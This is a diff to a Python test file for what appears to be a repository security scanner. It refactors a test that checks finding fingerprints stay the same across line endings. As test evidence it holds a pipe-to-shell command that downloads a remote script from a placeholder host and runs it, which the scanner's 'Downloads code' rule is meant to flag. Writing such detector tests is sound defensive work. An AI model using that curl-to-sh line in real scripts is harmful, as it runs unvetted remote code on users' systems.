@@ -142,23 +142,20 @@ def test_surrogate_text_is_hashed_without_exposing_or_encoding_it() -> None:
 
 
 def test_raw_multiline_matches_normalize_line_endings_before_serialization(tmp_path: Path) -> None:
-    from helpers import builtin_rules
-    from repovet.engine.checks.base import Match
-    from repovet.engine.context import ScanContext
-    from repovet.engine.runner import make_finding
+    from repovet.analysis.ir import AnalyzerContext, RepoIndex
+    from repovet.catalog import default_catalog
     from repovet.limits import DEFAULT_LIMITS
     from repovet.models import CoverageCollector
     from repovet.sources.local import LocalTree
 
-    rules = builtin_rules()
-    rule = rules.get("RC-DLX-001")
-    assert rule is not None
+    catalog = default_catalog()
     coverage = CoverageCollector()
-    ctx = ScanContext(
-        LocalTree(tmp_path, DEFAULT_LIMITS, coverage), rules, DEFAULT_LIMITS, coverage
-    )
+    index = RepoIndex(LocalTree(tmp_path, DEFAULT_LIMITS, coverage), DEFAULT_LIMITS, coverage)
     unix = "curl https://example.invalid/i.sh |\nsh"
     windows = unix.replace("\n", "\r\n")
-    one = make_finding(rule, "a.sh", Match(evidence=unix, values={"match": unix}), ctx)
-    two = make_finding(rule, "a.sh", Match(evidence=windows, values={"match": windows}), ctx)
+    ctx_one = AnalyzerContext(index, catalog)
+    ctx_two = AnalyzerContext(index, catalog)
+    one = ctx_one.emit("RC-DLX-001", "a.sh", 1, "Downloads code", evidence=unix)
+    two = ctx_two.emit("RC-DLX-001", "a.sh", 1, "Downloads code", evidence=windows)
+    assert one is not None and two is not None
     assert fingerprint(one) == fingerprint(two)
